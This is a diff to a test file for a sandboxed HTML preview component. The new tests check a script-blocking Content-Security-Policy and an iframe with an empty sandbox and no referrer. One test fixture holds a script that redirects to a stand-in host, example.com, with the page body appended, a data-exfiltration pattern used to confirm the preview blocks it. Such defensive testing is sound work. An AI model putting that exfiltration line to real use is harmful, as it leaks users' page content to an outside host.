@@ -2,7 +2,7 @@ import {test} from 'node:test';
 import assert from 'node:assert/strict';
 import {createElement} from 'react';
 import {renderToStaticMarkup} from 'react-dom/server';
-import {HTML_PREVIEW_MAX_URL_LENGTH,HTML_PREVIEW_POLICY,HTML_PREVIEW_PROLOGUE,htmlPreviewSource,htmlPreviewUrl,isHtmlPreviewPath,wellFormed,withPreviewCsp} from '../shared/html-preview';
+import {HTML_PREVIEW_MAX_URL_LENGTH,HTML_PREVIEW_POLICY,HTML_PREVIEW_PROLOGUE,HTML_PREVIEW_STATIC_POLICY,HTML_PREVIEW_STATIC_PROLOGUE,htmlPreviewSource,htmlPreviewUrl,isHtmlPreviewPath,wellFormed,withPreviewCsp} from '../shared/html-preview';
 import {HtmlFrame} from '../client/html-frame';
 import {TEXT_EXTENSIONS} from '../shared/edit';
 
@@ -12,6 +12,12 @@ const PREFIX='data:text/html;charset=utf-8,';
 test('the policy matches Paseo\'s HTML preview exactly',()=>{
   assert.equal(HTML_PREVIEW_POLICY,POLICY);
   assert.equal(HTML_PREVIEW_PROLOGUE,`<!doctype html><meta http-equiv="Content-Security-Policy" content="${POLICY}">`);
+});
+
+test('a preview not allowed to run scripts refuses every script, and is otherwise the same policy',()=>{
+  assert.equal(HTML_PREVIEW_STATIC_POLICY,POLICY.replace("script-src 'unsafe-inline' 'unsafe-eval' blob:","script-src 'none'"));
+  assert.ok(withPreviewCsp('<p>x</p>',false).startsWith(HTML_PREVIEW_STATIC_PROLOGUE));
+  assert.equal(decodeURIComponent(htmlPreviewUrl('<p>x</p>',false).slice(PREFIX.length)),HTML_PREVIEW_STATIC_PROLOGUE+'<p>x</p>');
 });
 
 test('the policy comes before the whole file, which is kept verbatim',()=>{
@@ -47,9 +53,20 @@ test('only .html and .htm files get a rendered preview',()=>{
   assert.deepEqual(TEXT_EXTENSIONS.filter(ext=>isHtmlPreviewPath(`file.${ext}`)),['html','htm']);
 });
 
-test('the web frame is sandboxed to scripts only, sends no referrer and loads the data URL',()=>{
-  const html='<!doctype html><script>document.title="x"</script><p>Hi</p>';
+test('the web frame runs no scripts by default: empty sandbox, static policy, no referrer',()=>{
+  const html='<!doctype html><script>location="https://example.com/?"+document.body.innerHTML</script><p>Hi</p>';
   const markup=renderToStaticMarkup(createElement(HtmlFrame,{html,fallback:()=>'unavailable'}));
+  const attrs=Object.fromEntries([...markup.matchAll(/([a-zA-Z-]+)="([^"]*)"/g)].map(m=>[m[1],m[2]]));
+  assert.match(markup,/^<iframe /);
+  assert.equal(attrs.sandbox,'');
+  assert.equal(attrs.referrerPolicy??attrs.referrerpolicy,'no-referrer');
+  assert.equal(attrs.src.replace(/&#x27;/g,"'").replace(/&amp;/g,'&'),htmlPreviewUrl(html,false));
+  for(const forbidden of ['allow-','srcdoc','allow='])assert.equal(markup.includes(forbidden),false,forbidden);
+});
+
+test('a web frame allowed to run scripts is sandboxed to scripts only and loads the data URL',()=>{
+  const html='<!doctype html><script>document.title="x"</script><p>Hi</p>';
+  const markup=renderToStaticMarkup(createElement(HtmlFrame,{html,scripts:true,fallback:()=>'unavailable'}));
   const attrs=Object.fromEntries([...markup.matchAll(/([a-zA-Z-]+)="([^"]*)"/g)].map(m=>[m[1],m[2]]));
   assert.match(markup,/^<iframe /);
   assert.equal(attrs.sandbox,'allow-scripts');
